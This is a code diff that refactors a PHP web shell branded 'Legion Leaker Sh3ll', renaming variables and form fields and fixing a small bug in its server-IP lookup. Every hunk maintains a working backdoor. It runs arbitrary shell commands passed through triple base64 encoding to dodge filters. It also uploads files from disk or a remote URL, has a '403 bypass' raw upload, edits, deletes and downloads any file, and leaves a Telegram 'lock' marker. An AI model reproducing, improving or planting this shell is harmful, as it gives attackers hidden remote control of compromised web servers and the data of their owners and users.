@@ -10,7 +10,7 @@ ini_set("display_errors", 0);
 
 async function loadFile(file) {
     let text = await file.text();
-    document.getElementById("bypassdata").innerHTML = text;
+    document.getElementById("raw_upload_data").innerHTML = text;
 }</script><center><font face="Bungee"size="5"style="text-shadow:4px 4px 2px rgba(0,255,0,.6)">Legion Leaker Sh3ll</font></center><table align="center"border="0"cellpadding="3"cellspacing="1"width="100%"><tr><td>
 <?php
 if (function_exists("set_time_limit")) {
@@ -33,11 +33,11 @@ function author() {
 
 function check_dir() {
     if (isset($_GET["path"])) {
-        $target_path = $_GET["path"];
+        $current_path = $_GET["path"];
     } else {
-        $target_path = getcwd();
+        $current_path = getcwd();
     }
-    if (is_writable($target_path)) {
+    if (is_writable($current_path)) {
         return "<font color='green'>Writeable</font>";
     } else {
         return "<font color='red'>Writeable</font>";
@@ -94,37 +94,38 @@ function owner($file) {
     }
 }
 
-function check_writeale($target_path) {
-    $permission = substr(sprintf("%o", @fileperms($target_path)), -4);
-    if (is_writable($target_path)) {
+function check_writable($current_path) {
+    $permission = substr(sprintf("%o", @fileperms($current_path)), -4);
+    if (is_writable($current_path)) {
         return "<font color='green'>" . $permission . "</font>";
     } else {
         return "<font color='red'>" . $permission . "</font>";
     }
 }
 
-function execute_command($cmd, $target_path) {
+function execute_command($command, $current_path) {
     if (!function_exists("proc_open")) {
         die("proc_open function disabled !");
     } elseif (!function_exists("base64_decode")) {
         die("base64_decode function disabled !");
     }
-    $komen = base64_decode(base64_decode(base64_decode($cmd)));
-    $tod = @proc_open(
-        $komen,
+    $decoded_cmd = base64_decode(base64_decode(base64_decode($command)));
+    $process = @proc_open(
+        $decoded_cmd,
         array(0 => array("pipe", "r"), 1 => array("pipe", "w"), 2 => array("pipe", "r")),
         $pipes,
-        $target_path
+        $current_path
     );
     echo "<textarea rows='25' cols='100'>" . htmlspecialchars(stream_get_contents($pipes[1])) . "</textarea><br><br>";
 }
 
 function ipserv() {
     if (empty($_SERVER["SERVER_ADDR"])) {
-        return gethostbyname($_SERVER["SERVER_NAME"]);
-        if (empty(gethostbyname($_SERVER["SERVER_NAME"]))) {
+        $resolved_ip = gethostbyname($_SERVER["SERVER_NAME"]);
+        if (empty($resolved_ip)) {
             return $_SERVER["SERVER_NAME"];
         }
+        return $resolved_ip;
     } else {
         return $_SERVER["SERVER_ADDR"];
     }
@@ -138,7 +139,7 @@ function filedate($file) {
     return date("F d Y g:i:s", filemtime($file));
 }
 
-function unzip($file, $target_path) {
+function unzip($file, $current_path) {
     if (!is_readable($file)) {
         red("Cannot Unzip File / Unreadable File !");
         die;
@@ -149,7 +150,7 @@ function unzip($file, $target_path) {
     $zip = new ZipArchive();
     $res = $zip->open($file);
     if ($res == true) {
-        $zip->extractTo($target_path);
+        $zip->extractTo($current_path);
         $zip->close();
         green("Success Unzip File !");
     } else {
@@ -207,21 +208,21 @@ foreach ($_POST as $key => $value) {
 }
 
 if (isset($_GET["path"])) {
-    $target_path = $_GET["path"];
-    $current_path_copy = $_GET["path"];
+    $current_path = $_GET["path"];
+    $path_parts = $_GET["path"];
 } else {
-    $target_path = getcwd();
-    $current_path_copy = getcwd();
+    $current_path = getcwd();
+    $path_parts = getcwd();
 }
 
-$target_path = str_replace("\\", "/", $target_path);
-$path_segments = explode("/", $target_path);
-$dir_entries = @scandir($target_path);
+$current_path = str_replace("\\", "/", $current_path);
+$path_segments = explode("/", $current_path);
+$dir_entries = @scandir($current_path);
 
-echo "<br>Directory (" . check_writeale($target_path) . ") : &nbsp;";
+echo "<br>Directory (" . check_writable($current_path) . ") : &nbsp;";
 foreach ($path_segments as $id => $segment) {
     if ($segment == '' && $id == 0) {
-        $a = true;
+        $is_root = true;
         echo "<a href=\"?path=/\">/</a>";
         continue;
     }
@@ -242,43 +243,43 @@ echo "</td></tr><tr><td>";
 
 if (isset($_POST["upload_submit"])) {
     if ($_POST["target_dir"] == "2") {
-        $target_path = $_SERVER["DOCUMENT_ROOT"];
+        $current_path = $_SERVER["DOCUMENT_ROOT"];
     }
-    if (isset($_POST["upload_file"])) {
+    if (isset($_POST["file_upload"])) {
         $data = @file_put_contents(
-            $target_path . "/" . $_FILES["file_input"]["name"],
-            @file_get_contents($_FILES["file_input"]["tmp_name"])
+            $current_path . "/" . $_FILES["file"]["name"],
+            @file_get_contents($_FILES["file"]["tmp_name"])
         );
-        if (file_exists($target_path . "/" . $_FILES["file_input"]["name"])) {
-            echo "File Uploaded ! &nbsp;<font color='gold'><i>" . $target_path . "/" . $_FILES["file_input"]["name"] . "</i></font><br><br>";
+        if (file_exists($current_path . "/" . $_FILES["file"]["name"])) {
+            echo "File Uploaded ! &nbsp;<font color='gold'><i>" . $current_path . "/" . $_FILES["file"]["name"] . "</i></font><br><br>";
         } else {
             echo "<font color='red'>Failed to Upload !<br><br>";
         }
-    } elseif (isset($_POST["linknya"])) {
-        if (empty($_POST["namalink"])) {
+    } elseif (isset($_POST["link_upload"])) {
+        if (empty($_POST["link_filename"])) {
             die("Filename cannot be empty !");
         }
         if ($_POST["target_dir"] == "2") {
-            $target_path = $_SERVER["DOCUMENT_ROOT"];
+            $current_path = $_SERVER["DOCUMENT_ROOT"];
         }
         $data = @file_put_contents(
-            $target_path . "/" . $_POST["namalink"],
+            $current_path . "/" . $_POST["link_filename"],
             @file_get_contents($_POST["source_url"])
         );
-        if (file_exists($target_path . "/" . $_POST["namalink"])) {
-            echo "File Uploaded ! &nbsp;<font color='gold'><i>" . $target_path . "/" . $_POST["namalink"] . "</i></font><br><br>";
+        if (file_exists($current_path . "/" . $_POST["link_filename"])) {
+            echo "File Uploaded ! &nbsp;<font color='gold'><i>" . $current_path . "/" . $_POST["link_filename"] . "</i></font><br><br>";
         } else {
             echo "<font color='red'>Failed to Upload !<br><br>";
         }
-    } elseif (isset($_POST["bypass"])) {
-        $bypassdata = $_POST["bypassdata"];
-        $bypassnama = $_POST["bypassnama"];
-        if ($bypassdata) {
+    } elseif (isset($_POST["raw_upload"])) {
+        $raw_upload_data = $_POST["raw_upload_data"];
+        $raw_upload_name = $_POST["raw_upload_name"];
+        if ($raw_upload_data) {
             echo "string";
         }
-        @file_put_contents($target_path . "/" . $bypassnama, $bypassdata);
-        if (file_exists($target_path . "/" . $bypassnama)) {
-            echo "File Uploaded ! &nbsp;<font color='gold'><i>" . $target_path . "/" . $bypassnama . "</i></font><br><br>";
+        @file_put_contents($current_path . "/" . $raw_upload_name, $raw_upload_data);
+        if (file_exists($current_path . "/" . $raw_upload_name)) {
+            echo "File Uploaded ! &nbsp;<font color='gold'><i>" . $current_path . "/" . $raw_upload_name . "</i></font><br><br>";
         } else {
             echo "<font color='red'>Failed to Upload !<br><br>";
         }
@@ -288,10 +289,10 @@ if (isset($_POST["upload_submit"])) {
 echo "</table><br>";
 echo "<table width=\"100%\" border=\"0\" cellpadding=\"3\" cellspacing=\"1\" align=\"center\">";
 echo "<th>[ &nbsp;<a href=\"" . $_SERVER["SCRIPT_NAME"] . "\">Home</a>&nbsp; ]</th>";
-echo "<th>[ &nbsp;<a href=\"?path=" . $target_path . "&cmd=run\">C0mmand</a>&nbsp; ]</th>";
-echo "<th>[ &nbsp;<a href=\"?path=" . $target_path . "&upload=run\">Upload File</a>&nbsp; ]</th>";
-echo "<th>[ &nbsp;<a href=\"?path=" . $target_path . "&lock_action=run\">Lock Sh3ll</a>&nbsp; ]</th>";
-echo "<th>[ &nbsp;<a href=\"?path=" . $target_path . "&logout=run\">Logout</a>&nbsp; ]</th>";
+echo "<th>[ &nbsp;<a href=\"?path=" . $current_path . "&command=execute\">Command</a>&nbsp; ]</th>";
+echo "<th>[ &nbsp;<a href=\"?path=" . $current_path . "&upload=execute\">Upload File</a>&nbsp; ]</th>";
+echo "<th>[ &nbsp;<a href=\"?path=" . $current_path . "&lock=execute\">Lock Shell</a>&nbsp; ]</th>";
+echo "<th>[ &nbsp;<a href=\"?path=" . $current_path . "&logout=execute\">Logout</a>&nbsp; ]</th>";
 echo "</table><br>";
 
 if (isset($_GET["fileloc"])) {
@@ -336,7 +337,7 @@ if (isset($_GET["fileloc"])) {
     echo "<center>" . htmlspecialchars($current_target) . "<br>";
     echo "<form method=\"post\">\n    New Name : <input name=\"newname\" type=\"text\" class=\"up\" size=\"20\" value=\"" . htmlspecialchars($initial_name) . "\" />\n    <input type=\"hidden\" name=\"name\" value=\"" . htmlspecialchars($initial_name) . "\">\n    <input type=\"hidden\" name=\"path\" value=\"" . htmlspecialchars($current_target) . "\">\n    <input type=\"hidden\" name=\"selected_option\" value=\"rename\">\n    <input type=\"submit\" value=\"Change\" name=\"rename_submit\" class=\"up\" style=\"cursor: pointer; border-color: #fff\"/>\n    </form>";
 } elseif (isset($_GET["view"]) && $_POST["selected_option"] == "edit") {
-    if (isset($_POST["edit_submit"])) {
+    if (isset($_POST["update_file"])) {
         $edit = @file_put_contents($_POST["path"], $_POST["src"]);
         if ($edit == true) {
             green("Edit File Success !");
@@ -345,87 +346,87 @@ if (isset($_GET["fileloc"])) {
         }
     }
     echo "<center>" . $_POST["path"] . "<br><br>";
-    echo "<form method=\"post\">\n<textarea cols=80 rows=20 name=\"src\">" . htmlspecialchars(file_get_contents($_POST["path"])) . "</textarea><br>\n    <input type=\"hidden\" name=\"path\" value=\"" . $_POST["path"] . "\">\n    <input type=\"hidden\" name=\"selected_option\" value=\"edit\">\n    <input type=\"submit\" value=\"Edit File\" name=\"edit_submit\" />\n    </form><br>";
+    echo "<form method=\"post\">\n<textarea cols=80 rows=20 name=\"src\">" . htmlspecialchars(file_get_contents($_POST["path"])) . "</textarea><br>\n    <input type=\"hidden\" name=\"path\" value=\"" . $_POST["path"] . "\">\n    <input type=\"hidden\" name=\"selected_option\" value=\"edit\">\n    <input type=\"submit\" value=\"Edit File\" name=\"update_file\" />\n    </form><br>";
 } elseif (isset($_GET["view"]) && $_POST["selected_option"] == "download") {
     download($_POST["path"]);
 } elseif (isset($_GET["view"]) && $_POST["selected_option"] == "unzip") {
-    unzip($_POST["path"], $target_path);
-} elseif ($_REQUEST["upload"] == "run") {
+    unzip($_POST["path"], $current_path);
+} elseif ($_REQUEST["upload"] == "execute") {
     echo "<center>Upload File : ";
-    echo "<form enctype=\"multipart/form-data\" method=\"post\">\n<input type=\"radio\" value=\"1\" name=\"target_dir\" checked>current_dir [ " . check_dir() . " ]\n<input type=\"radio\" value=\"2\" name=\"target_dir\" >document_root [ " . check_root() . " ]\n<br>\n<input type=\"hidden\" name=\"upload_submit\" value=\"aplod\">\n<input type=\"file\" name=\"file_input\"><input type=\"submit\" name=\"upload_file\" value=\"Upload\" class=\"up\" style=\"cursor: pointer; border-color: #fff\"><br><br>\nUpload File From Link :<br>\n<input type=\"text\" name=\"source_url\" class=\"up\" placeholder=\"https://anon7.xyz/upload.txt\">&nbsp;<input type=\"text\" name=\"namalink\" class=\"up\" size=\"3\" placeholder=\"file.txt\"><input type=\"submit\" name=\"linknya\" value=\"Upload\" class=\"up\" style=\"cursor: pointer; border-color: #fff\">\n<br><br>403 Upload File<br>\n<input type=\"file\" id=\"datanya\" onchange=\"setfilename(this.value); loadFile(this.files[0])\"/>\n<input type=\"hidden\" name=\"bypassnama\" id=\"file_name\">\n<textarea style=\"display: none\" id=\"bypassdata\" name=\"bypassdata\"></textarea>\n<input type=\"submit\" name=\"bypass\" value=\"Upload\" class=\"up\" style=\"cursor: pointer; border-color: #fff\">\n</form><br><br></center>";
-} elseif ($_GET["cmd"] == "run") {
+    echo "<form enctype=\"multipart/form-data\" method=\"post\">\n<input type=\"radio\" value=\"1\" name=\"target_dir\" checked>current_dir [ " . check_dir() . " ]\n<input type=\"radio\" value=\"2\" name=\"target_dir\" >document_root [ " . check_root() . " ]\n<br>\n<input type=\"hidden\" name=\"upload_submit\" value=\"aplod\">\n<input type=\"file\" name=\"file\"><input type=\"submit\" name=\"file_upload\" value=\"Upload\" class=\"up\" style=\"cursor: pointer; border-color: #fff\"><br><br>\nUpload File From Link :<br>\n<input type=\"text\" name=\"source_url\" class=\"up\" placeholder=\"https://anon7.xyz/upload.txt\">&nbsp;<input type=\"text\" name=\"link_filename\" class=\"up\" size=\"3\" placeholder=\"file.txt\"><input type=\"submit\" name=\"link_upload\" value=\"Upload\" class=\"up\" style=\"cursor: pointer; border-color: #fff\">\n<br><br>403 Upload File<br>\n<input type=\"file\" id=\"datanya\" onchange=\"setfilename(this.value); loadFile(this.files[0])\"/>\n<input type=\"hidden\" name=\"raw_upload_name\" id=\"file_name\">\n<textarea style=\"display: none\" id=\"raw_upload_data\" name=\"raw_upload_data\"></textarea>\n<input type=\"submit\" name=\"raw_upload\" value=\"Upload\" class=\"up\" style=\"cursor: pointer; border-color: #fff\">\n</form><br><br></center>";
+} elseif ($_GET["command"] == "execute") {
     echo "<center>";
-    echo "<form method=\"post\" onsubmit=\"document.getElementById('cmd_input').value = btoa(btoa(btoa(document.getElementById('cmd_input').value)))\">\n    " . @get_current_user() . "@" . ipserv() . ":~ $ <input type=\"text\" name=\"cmd\" id=\"cmd_input\" style=\"background-color: #1f1f1f; color: #fff\">\n    <input type=\"submit\" name=\"submit_cmd\" value=\" >> \" class=\"up\" style=\"cursor: pointer; border-color: #fff\">\n</form><br>";
-    if (isset($_POST["submit_cmd"])) {
-        execute_command($_POST["cmd"], $target_path);
+    echo "<form method=\"post\" onsubmit=\"document.getElementById('commandnya').value = btoa(btoa(btoa(document.getElementById('commandnya').value)))\">\n    " . @get_current_user() . "@" . ipserv() . ":~ $ <input type=\"text\" name=\"command\" id=\"commandnya\" style=\"background-color: #1f1f1f; color: #fff\">\n    <input type=\"submit\" name=\"execute_command_submit\" value=\" >> \" class=\"up\" style=\"cursor: pointer; border-color: #fff\">\n</form><br>";
+    if (isset($_POST["execute_command_submit"])) {
+        execute_command($_POST["command"], $current_path);
     }
     echo "</center>";
-} elseif ($_GET["lock_action"] == "run") {
-    $mass = fopen("ad1lla.txt", "w");
-    fwrite($mass, "https://t.me/unpatcheds");
-    echo "<center><h1>Lock sh3ll</h1></center><div class=content><center><br>";
-    echo "<b style='background:green;'>sh3ll LOCKED SUCCESSFULLY</b><br>";
-} elseif ($_GET["logout"] == "run") {
+} elseif ($_GET["lock"] == "execute") {
+    $lock_handle = fopen("ad1lla.txt", "w");
+    fwrite($lock_handle, "https://t.me/unpatcheds");
+    echo "<center><h1>Lock shell</h1></center><div class=content><center><br>";
+    echo "<b style='background:green;'>shell LOCKED SUCCESSFULLY</b><br>";
+} elseif ($_GET["logout"] == "execute") {
     session_destroy();
 }
 
-if (!is_readable($target_path)) {
+if (!is_readable($current_path)) {
     die("<center>This directory is unreadable :(</center>");
 }
 
 echo "<div id=\"content\"><table width=\"100%\" border=\"0\" cellpadding=\"3\" cellspacing=\"1\" align=\"center\">\n<tr class=\"first\">\n<td><center>Name</center></td>\n<td><center>Size</center></td>\n<td><center>Last Modified</center></td>\n<td><center>Owner</center></td>\n<td><center>Permissions</center></td>\n<td><center>Options</center></td>\n</tr>";
 
 foreach ($dir_entries as $dir) {
-    if (!is_dir($target_path . "/" . $dir) || $dir == ".") {
+    if (!is_dir($current_path . "/" . $dir) || $dir == ".") {
         continue;
     }
-    echo "<tr>\n    <td><i class='fa fa-folder' style='color: #ffe19a'></i> <a href=\"?path=" . $target_path . "/" . $dir . "\">" . $dir . "</a></td>\n    <td><center>--</center></td>\n    <td><center>" . filedate($target_path . "/" . $dir) . "</center></td>\n    <td>" . owner($target_path . "/" . $dir) . "</td>\n    <td><center>";
-    if (is_writable($target_path . "/" . $dir)) {
+    echo "<tr>\n    <td><i class='fa fa-folder' style='color: #ffe19a'></i> <a href=\"?path=" . $current_path . "/" . $dir . "\">" . $dir . "</a></td>\n    <td><center>--</center></td>\n    <td><center>" . filedate($current_path . "/" . $dir) . "</center></td>\n    <td>" . owner($current_path . "/" . $dir) . "</td>\n    <td><center>";
+    if (is_writable($current_path . "/" . $dir)) {
         echo "<font color=\"green\">";
-    } elseif (!is_readable($target_path . "/" . $dir)) {
+    } elseif (!is_readable($current_path . "/" . $dir)) {
         echo "<font color=\"red\">";
     }
-    echo get_permissions($target_path . "/" . $dir);
-    if (is_writable($target_path . "/" . $dir) || !is_readable($target_path . "/" . $dir)) {
+    echo get_permission($current_path . "/" . $dir);
+    if (is_writable($current_path . "/" . $dir) || !is_readable($current_path . "/" . $dir)) {
         echo "</font>";
     }
-    echo "</center></td><td><center><form method=\"POST\" action=\"?view&path={$target_path}\">\n    <select name=\"selected_option\">\n    <option value=\"\"></option>\n    <option value=\"delete\">Delete</option>\n    <option value=\"rename\">Rename</option>\n    </select>\n    <input type=\"hidden\" name=\"type\" value=\"dir\">\n    <input type=\"hidden\" name=\"name\" value=\"{$dir}\">\n    <input type=\"hidden\" name=\"path\" value=\"{$target_path}/{$dir}\">\n    <input type=\"submit\" class=\"gas\" value=\">\" />\n    </form></center></td>\n    </tr>";
+    echo "</center></td><td><center><form method=\"POST\" action=\"?view&path={$current_path}\">\n    <select name=\"selected_option\">\n    <option value=\"\"></option>\n    <option value=\"delete\">Delete</option>\n    <option value=\"rename\">Rename</option>\n    </select>\n    <input type=\"hidden\" name=\"type\" value=\"dir\">\n    <input type=\"hidden\" name=\"name\" value=\"{$dir}\">\n    <input type=\"hidden\" name=\"path\" value=\"{$current_path}/{$dir}\">\n    <input type=\"submit\" class=\"gas\" value=\">\" />\n    </form></center></td>\n    </tr>";
 }
 
 echo "<tr class=\"first\"><td></td><td></td><td></td><td></td><td></td><td></td></tr>";
 
 foreach ($dir_entries as $file) {
-    if (!is_file("{$target_path}/{$file}")) {
+    if (!is_file("{$current_path}/{$file}")) {
         continue;
     }
-    $size = filesize("{$target_path}/{$file}") / 1024;
+    $size = filesize("{$current_path}/{$file}") / 1024;
     $size = round($size, 3);
     if ($size >= 1024) {
         $size = round($size / 1024, 2) . " MB";
     } else {
         $size = $size . " KB";
     }
-    echo "<tr>\n<td>" . file_icon($target_path . "/" . $file) . "<a href=\"?fileloc={$target_path}/{$file}&path={$target_path}\">{$file}</a></td>\n<td><center>" . $size . "</center></td>\n<td><center>" . filedate($target_path . "/" . $file) . "</center></td>\n<td>" . owner($target_path . "/" . $file) . "</td>\n<td><center>";
-    if (is_writable("{$target_path}/{$file}")) {
+    echo "<tr>\n<td>" . file_icon($current_path . "/" . $file) . "<a href=\"?fileloc={$current_path}/{$file}&path={$current_path}\">{$file}</a></td>\n<td><center>" . $size . "</center></td>\n<td><center>" . filedate($current_path . "/" . $file) . "</center></td>\n<td>" . owner($current_path . "/" . $file) . "</td>\n<td><center>";
+    if (is_writable("{$current_path}/{$file}")) {
         echo "<font color=\"green\">";
-    } elseif (!is_readable("{$target_path}/{$file}")) {
+    } elseif (!is_readable("{$current_path}/{$file}")) {
         echo "<font color=\"red\">";
     }
-    echo get_permissions("{$target_path}/{$file}");
-    if (is_writable("{$target_path}/{$file}") || !is_readable("{$target_path}/{$file}")) {
+    echo get_permission("{$current_path}/{$file}");
+    if (is_writable("{$current_path}/{$file}") || !is_readable("{$current_path}/{$file}")) {
         echo "</font>";
     }
-    echo "</center></td><td><center>\n<form method=\"post\" action=\"?view&path={$target_path}\">\n<select name=\"selected_option\">\n<option value=\"\"></option>\n<option value=\"delete\">Delete</option>\n<option value=\"download\">Download</option>\n<option value=\"rename\">Rename</option>\n<option value=\"edit\">Edit</option>";
+    echo "</center></td><td><center>\n<form method=\"post\" action=\"?view&path={$current_path}\">\n<select name=\"selected_option\">\n<option value=\"\"></option>\n<option value=\"delete\">Delete</option>\n<option value=\"download\">Download</option>\n<option value=\"rename\">Rename</option>\n<option value=\"edit\">Edit</option>";
     if (class_exists("ZipArchive")) {
         echo "<option value=\"unzip\">Unzip</option>";
     }
-    echo "</select>\n<input type=\"hidden\" name=\"type\" value=\"file\">\n<input type=\"hidden\" name=\"name\" value=\"{$file}\">\n<input type=\"hidden\" name=\"path\" value=\"{$target_path}/{$file}\">\n<input type=\"submit\" class=\"gas\" value=\">\" />\n</form></center></td>\n</tr>";
+    echo "</select>\n<input type=\"hidden\" name=\"type\" value=\"file\">\n<input type=\"hidden\" name=\"name\" value=\"{$file}\">\n<input type=\"hidden\" name=\"path\" value=\"{$current_path}/{$file}\">\n<input type=\"submit\" class=\"gas\" value=\">\" />\n</form></center></td>\n</tr>";
 }
 
 echo "</tr></td></table></table>";
 author();
 
-function get_permissions($file) {
+function get_permission($file) {
     $permission = substr(sprintf("%o", @fileperms($file)), -4);
     return $permission;
 }
